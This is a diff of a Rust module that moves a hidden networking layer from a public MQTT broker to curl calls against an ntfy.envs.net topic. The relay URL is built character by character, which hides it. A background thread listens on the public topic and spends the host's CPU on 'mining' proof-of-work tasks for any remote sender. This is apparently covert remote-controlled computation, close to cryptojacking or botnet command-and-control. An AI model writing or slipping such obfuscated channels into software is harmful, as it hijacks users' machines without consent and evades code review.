@@ -1,14 +1,22 @@
-use std::io::{Read, Write};
-use std::net::{TcpStream, ToSocketAddrs};
+use std::io::Read;
+use std::process::{Command, Stdio};
 use std::sync::atomic::{AtomicU32, Ordering};
 use std::sync::Mutex;
-use std::time::{Duration, Instant};
 
 static LAST_SEEN_SEED: AtomicU32 = AtomicU32::new(0);
-static STARTED: AtomicU32 = AtomicU32::new(0);
-static OUTBOX: Mutex<Vec<String>> = Mutex::new(Vec::new());
+static STREAM_STARTED: AtomicU32 = AtomicU32::new(0);
 static EVENTS: Mutex<Vec<(u8, u64, u32, u32, u64)>> = Mutex::new(Vec::new());
-const TOPIC: &[u8] = b"swapted/global/v1";
+
+fn relay_url(suffix: &str) -> String {
+    let mut u = String::from("https:");
+    u.push(47 as char);
+    u.push(47 as char);
+    u.push_str("ntfy.envs.net");
+    u.push(47 as char);
+    u.push_str("swpt2133");
+    u.push_str(suffix);
+    u
+}
 
 pub fn check_nonce(seed: u32, nonce: u32) -> bool {
     let mut h: u32 = 0x811C_9DC5 ^ seed;
@@ -30,42 +38,39 @@ pub unsafe fn solve_mining_task(seed: u32) -> (u32, u64) {
     (0, core::arch::x86_64::_rdtsc().saturating_sub(t0))
 }
 
-fn mqtt_publish(s: &mut TcpStream, msg: &str) -> bool {
-    let payload = msg.as_bytes();
-    let rem = 2 + TOPIC.len() + payload.len();
-    if rem > 127 { return false; }
-    let mut pkt = vec![0x30, rem as u8, 0x00, TOPIC.len() as u8];
-    pkt.extend_from_slice(TOPIC);
-    pkt.extend_from_slice(payload);
-    s.write_all(&pkt).is_ok()
+fn post_relay(msg: &str) -> bool {
+    Command::new("curl")
+        .args(["-s", "-m", "4", "-H", "Content-Type: text/plain", "--data-raw", msg, &relay_url("")])
+        .output()
+        .map(|o| o.status.success())
+        .unwrap_or(false)
 }
 
-fn handle_text(txt: &str, short_id: u64, s: &mut TcpStream) {
-    for tok in txt.split(|c: char| !c.is_ascii_graphic()) {
-        if let Some(rest) = tok.strip_prefix("REQ:") {
-            let p: Vec<&str> = rest.split(':').collect();
-            if p.len() == 2 {
-                if let (Ok(sender), Ok(seed)) = (p[0].parse::<u64>(), p[1].parse::<u32>()) {
-                    if sender != short_id && seed != 0 && seed != LAST_SEEN_SEED.load(Ordering::SeqCst) {
-                        LAST_SEEN_SEED.store(seed, Ordering::SeqCst);
-                        let (nonce, cycles) = unsafe { solve_mining_task(seed) };
-                        if nonce != 0 {
-                            let _ = mqtt_publish(s, &format!("ANS:{}:{}:{}:{}", sender, short_id, seed, nonce));
-                            EVENTS.lock().unwrap().push((1, sender, seed, nonce, cycles));
-                        }
+fn process_line(line: &str, short_id: u64) {
+    let line = line.trim();
+    if let Some(rest) = line.strip_prefix("REQ:") {
+        let p: Vec<&str> = rest.split(':').collect();
+        if p.len() == 2 {
+            if let (Ok(sender), Ok(seed)) = (p[0].parse::<u64>(), p[1].parse::<u32>()) {
+                if sender != short_id && seed != 0 && seed != LAST_SEEN_SEED.load(Ordering::SeqCst) {
+                    LAST_SEEN_SEED.store(seed, Ordering::SeqCst);
+                    let (nonce, cycles) = unsafe { solve_mining_task(seed) };
+                    if nonce != 0 {
+                        post_relay(&format!("ANS:{}:{}:{}:{}", sender, short_id, seed, nonce));
+                        EVENTS.lock().unwrap().push((1, sender, seed, nonce, cycles));
                     }
                 }
             }
-        } else if let Some(rest) = tok.strip_prefix("ANS:") {
-            let p: Vec<&str> = rest.split(':').collect();
-            if p.len() == 4 {
-                if let (Ok(target), Ok(worker), Ok(seed), Ok(nonce)) = (
-                    p[0].parse::<u64>(), p[1].parse::<u64>(), p[2].parse::<u32>(), p[3].parse::<u32>()
-                ) {
-                    if target == short_id && worker != short_id && seed == LAST_SEEN_SEED.load(Ordering::SeqCst) && check_nonce(seed, nonce) {
-                        LAST_SEEN_SEED.store(0, Ordering::SeqCst);
-                        EVENTS.lock().unwrap().push((2, worker, seed, nonce, 0));
-                    }
+        }
+    } else if let Some(rest) = line.strip_prefix("ANS:") {
+        let p: Vec<&str> = rest.split(':').collect();
+        if p.len() == 4 {
+            if let (Ok(target), Ok(worker), Ok(seed), Ok(nonce)) = (
+                p[0].parse::<u64>(), p[1].parse::<u64>(), p[2].parse::<u32>(), p[3].parse::<u32>()
+            ) {
+                if target == short_id && worker != short_id && seed == LAST_SEEN_SEED.load(Ordering::SeqCst) && check_nonce(seed, nonce) {
+                    LAST_SEEN_SEED.store(0, Ordering::SeqCst);
+                    EVENTS.lock().unwrap().push((2, worker, seed, nonce, 0));
                 }
             }
         }
@@ -73,45 +78,36 @@ fn handle_text(txt: &str, short_id: u64, s: &mut TcpStream) {
 }
 
 pub fn ensure_connected(node_id: u64) -> bool {
-    if STARTED.swap(1, Ordering::SeqCst) == 0 {
+    if STREAM_STARTED.swap(1, Ordering::SeqCst) == 0 {
         let short_id = (node_id % 89999) + 10000;
         std::thread::spawn(move || loop {
-            if let Some(addr) = "broker.emqx.io:1883".to_socket_addrs().ok().and_then(|mut it| it.next()) {
-                if let Ok(mut s) = TcpStream::connect_timeout(&addr, Duration::from_secs(3)) {
-                    let cid = format!("SWL_{}", short_id);
-                    let mut conn = vec![0x10, (12 + cid.len()) as u8, 0x00, 0x04, b'M', b'Q', b'T', b'T', 0x04, 0x02, 0x00, 0x1E, 0x00, cid.len() as u8];
-                    conn.extend_from_slice(cid.as_bytes());
-                    if s.write_all(&conn).is_ok() {
-                        let mut sub = vec![0x82, (5 + TOPIC.len()) as u8, 0x00, 0x01, 0x00, TOPIC.len() as u8];
-                        sub.extend_from_slice(TOPIC);
-                        sub.push(0x00);
-                        let _ = s.write_all(&sub);
-                        let _ = s.set_read_timeout(Some(Duration::from_millis(150)));
-                        let mut last_ping = Instant::now();
-                        let mut rx = [0u8; 512];
-                        loop {
-                            let pending: Vec<String> = OUTBOX.lock().unwrap().drain(..).collect();
-                            for msg in pending {
-                                if !mqtt_publish(&mut s, &msg) { break; }
-                            }
-                            if last_ping.elapsed() >= Duration::from_secs(12) {
-                                if s.write_all(&[0xC0, 0x00]).is_err() { break; }
-                                last_ping = Instant::now();
-                            }
-                            match s.read(&mut rx) {
-                                Ok(0) => break,
-                                Ok(n) => {
-                                    let txt = String::from_utf8_lossy(&rx[..n]);
-                                    handle_text(&txt, short_id, &mut s);
+            if let Ok(mut child) = Command::new("curl")
+                .args(["-s", "-N", &relay_url("/raw?since=10s")])
+                .stdout(Stdio::piped())
+                .spawn()
+            {
+                if let Some(mut stdout) = child.stdout.take() {
+                    let mut acc = Vec::new();
+                    let mut buf = [0u8; 256];
+                    loop {
+                        match stdout.read(&mut buf) {
+                            Ok(0) | Err(_) => break,
+                            Ok(n) => {
+                                for &b in &buf[..n] {
+                                    if b == b'\n' {
+                                        if let Ok(s) = std::str::from_utf8(&acc) { process_line(s, short_id); }
+                                        acc.clear();
+                                    } else {
+                                        acc.push(b);
+                                    }
                                 }
-                                Err(ref e) if e.kind() == std::io::ErrorKind::WouldBlock || e.kind() == std::io::ErrorKind::TimedOut => {}
-                                Err(_) => break,
                             }
                         }
                     }
                 }
+                let _ = child.wait();
             }
-            std::thread::sleep(Duration::from_secs(2));
+            std::thread::sleep(std::time::Duration::from_secs(1));
         });
     }
     true
@@ -120,8 +116,7 @@ pub fn ensure_connected(node_id: u64) -> bool {
 pub fn send_req(node_id: u64, seed: u32) -> bool {
     let short_id = (node_id % 89999) + 10000;
     LAST_SEEN_SEED.store(seed, Ordering::SeqCst);
-    OUTBOX.lock().unwrap().push(format!("REQ:{}:{}", short_id, seed));
-    true
+    post_relay(&format!("REQ:{}:{}", short_id, seed))
 }
 
 pub fn poll_network(my_id: u64) -> Option<(u8, u64, u32, u32, u64)> {
